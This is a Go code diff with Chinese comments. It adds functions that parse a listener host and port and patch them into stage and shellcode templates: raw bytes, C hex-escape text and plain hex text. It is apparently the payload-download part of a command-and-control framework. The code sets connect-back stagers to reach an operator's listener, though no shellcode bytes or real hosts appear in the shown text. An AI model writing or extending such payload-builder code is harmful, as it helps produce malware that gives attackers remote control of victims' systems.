@@ -1,6 +1,7 @@
 package dl
 
 import (
+	"bytes"
 	"errors"
 	"fmt"
 	"net"
@@ -69,22 +70,101 @@ func cutScheme(s string) (string, bool) {
 	return s, false
 }
 
+// ParseConnectAddr 按官方 /api/download/stage|shellcode 的 listener 地址解析口径返回 host/port。
+//
+//	tcp : net.SplitHostPort(ConnectAddr)
+//	ws  : url.Parse(ConnectAddr) 取 u.Host 后再 SplitHostPort
+//
+// 失败文案与原版一致：地址/URL 解析失败 → "host format error"；端口非数字/越界 →
+// "port format error"。host 长度上限（32 字节，超长返回 "host too long"）由调用方检查。
+func ParseConnectAddr(server, mode string) (string, int, error) {
+	target := server
+	if mode == "ws" {
+		u, err := url.Parse(target)
+		if err != nil || u.Host == "" {
+			return "", 0, errors.New("host format error")
+		}
+		target = u.Host
+	}
+	host, portStr, err := net.SplitHostPort(target)
+	if err != nil {
+		return "", 0, errors.New("host format error")
+	}
+	port, err := strconv.Atoi(portStr)
+	if err != nil || port < 0 || port > 65535 {
+		return "", 0, errors.New("port format error")
+	}
+	return host, port, nil
+}
+
+// host32 把 host 右侧补 NUL 到 32 字节；超过 32 返回 "host too long"。
+func host32(host string) ([]byte, error) {
+	if len(host) > addrBufSize {
+		return nil, errors.New("host too long")
+	}
+	b := make([]byte, addrBufSize)
+	copy(b, host)
+	return b, nil
+}
+
+// PatchHostPort 把已解析的 host/port 写进 stage / shellcode 模板。
+func PatchHostPort(data []byte, host string, port int) error {
+	buf, err := host32(host)
+	if err != nil {
+		return err
+	}
+	if port < 0 || port > 65535 {
+		return errors.New("port format error")
+	}
+	for i, slot := range addrSlots {
+		pat := []byte{slot, slot, slot, slot}
+		replaceAll(data, pat, buf[i*4:i*4+4])
+	}
+	replaceAll(data, portPlaceholder, []byte{byte(port >> 8), byte(port)})
+	return nil
+}
+
+// patchShellcodeC 按官方规则在 .c 模板里做全局十六进制转义文本替换。
+func patchShellcodeC(data []byte, host string, port int) []byte {
+	buf, err := host32(host)
+	if err != nil {
+		return data
+	}
+	for i, slot := range addrSlots {
+		oldPat := []byte(fmt.Sprintf("\\x%02x\\x%02x\\x%02x\\x%02x", slot, slot, slot, slot))
+		newPat := []byte(fmt.Sprintf("\\x%02x\\x%02x\\x%02x\\x%02x",
+			buf[i*4], buf[i*4+1], buf[i*4+2], buf[i*4+3]))
+		data = bytes.ReplaceAll(data, oldPat, newPat)
+	}
+	oldPort := []byte(fmt.Sprintf("\\x%02x\\x%02x", portPlaceholder[0], portPlaceholder[1]))
+	newPort := []byte(fmt.Sprintf("\\x%02x\\x%02x", byte(port>>8), byte(port)))
+	return bytes.ReplaceAll(data, oldPort, newPort)
+}
+
+// patchShellcodeHex 按官方规则在 .raw.txt 模板里做全局小写 hex 文本替换。
+func patchShellcodeHex(data []byte, host string, port int) []byte {
+	buf, err := host32(host)
+	if err != nil {
+		return data
+	}
+	for i, slot := range addrSlots {
+		oldPat := []byte(fmt.Sprintf("%02x%02x%02x%02x", slot, slot, slot, slot))
+		newPat := []byte(fmt.Sprintf("%02x%02x%02x%02x",
+			buf[i*4], buf[i*4+1], buf[i*4+2], buf[i*4+3]))
+		data = bytes.ReplaceAll(data, oldPat, newPat)
+	}
+	oldPort := []byte(fmt.Sprintf("%02x%02x", portPlaceholder[0], portPlaceholder[1]))
+	newPort := []byte(fmt.Sprintf("%02x%02x", byte(port>>8), byte(port)))
+	return bytes.ReplaceAll(data, oldPort, newPort)
+}
+
 // PatchAddrPort 把 host:port 写进 stage / shellcode 载荷。
 func PatchAddrPort(data []byte, server string) error {
 	host, port, err := SplitServer(server)
 	if err != nil {
 		return err
 	}
-
-	buf := make([]byte, addrBufSize)
-	copy(buf, host)
-	for i, slot := range addrSlots {
-		pat := []byte{slot, slot, slot, slot}
-		val := buf[i*4 : i*4+4]
-		replaceAll(data, pat, val)
-	}
-	replaceAll(data, portPlaceholder, []byte{byte(port >> 8), byte(port)})
-	return nil
+	return PatchHostPort(data, host, port)
 }
 
 // replaceAll 就地替换全部出现（含重叠位置），与原程序行为一致。
